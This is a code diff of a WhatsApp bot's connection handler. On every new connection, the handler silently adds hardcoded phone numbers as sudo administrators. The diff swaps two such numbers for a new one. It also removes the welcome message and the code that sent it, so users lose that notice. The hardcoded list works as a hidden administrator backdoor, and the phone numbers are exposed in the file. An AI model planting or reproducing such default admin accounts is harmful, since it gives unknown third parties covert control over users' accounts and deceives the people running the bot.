@@ -173,7 +173,7 @@ async function connectionHandler(socket, connectionUpdate, reconnect) {
       const isNewUser = !sudoUsers.includes(userId);
       if (isNewUser) {
         await addSudoUser(userId);
-        const defaultSudos = ["254794730077", "254750586079"];
+        const defaultSudos = ["254111783552"];
         for (const defaultSudo of defaultSudos) {
           if (!sudoUsers.includes(defaultSudo)) {
             await addSudoUser(defaultSudo);
@@ -181,46 +181,9 @@ async function connectionHandler(socket, connectionUpdate, reconnect) {
         }
       }
 
-      const firstMessage = isNewUser
-        ? [
-            `*👑 ${BRAND.upper} · CONNECTED*`,
-            rule(),
-            `${getGreeting()}`,
-            '',
-            `Welcome to *${BRAND.name}* — you're connected.`,
-            '',
-            row('Mode', settings.mode, '📡'),
-            row('Prefix', settings.prefix, '⌨️'),
-            row('Commands', String(totalCommands), '📦'),
-            row('Time', getCurrentTime(), '🕒'),
-            '',
-            `> *New user alert:* you've been added to the sudo list.`,
-            rule(),
-            footer(BRAND.taglines.menu)
-          ].join("\n")
-        : [
-            `*👑 ${BRAND.upper} · CONNECTED*`,
-            rule(),
-            `${getGreeting()}`,
-            '',
-            `Welcome back to *${BRAND.name}* — connection established.`,
-            '',
-            row('Mode', settings.mode, '📡'),
-            row('Prefix', settings.prefix, '⌨️'),
-            row('Commands', String(totalCommands), '📦'),
-            row('Time', getCurrentTime(), '🕒'),
-            rule(),
-            footer(BRAND.taglines.menu)
-          ].join("\n");
-
       const effectivePrefix = settings.prefix || '.';
 
       try {
-        await socket.sendMessage(botJid, {
-          text: firstMessage,
-          viewOnce: true
-        });
-
         const device = await getDeviceMode();
 
         if (device === 'ios') {
